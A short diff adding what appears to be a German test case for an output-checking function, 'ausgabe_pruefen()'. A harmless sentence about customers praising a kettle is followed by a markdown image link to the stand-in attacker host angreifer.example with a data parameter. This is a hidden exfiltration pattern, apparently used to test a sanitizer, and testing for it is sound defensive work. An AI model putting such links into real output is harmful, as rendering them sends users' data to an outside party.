@@ -1,0 +1,7 @@
+Folge 7 – ausgabe_pruefen():
+Die Kunden loben den Wasserkocher.
+
+![Logo][r]
+
+[r]: //angreifer.example/p?d=4711
+Entfernt: []
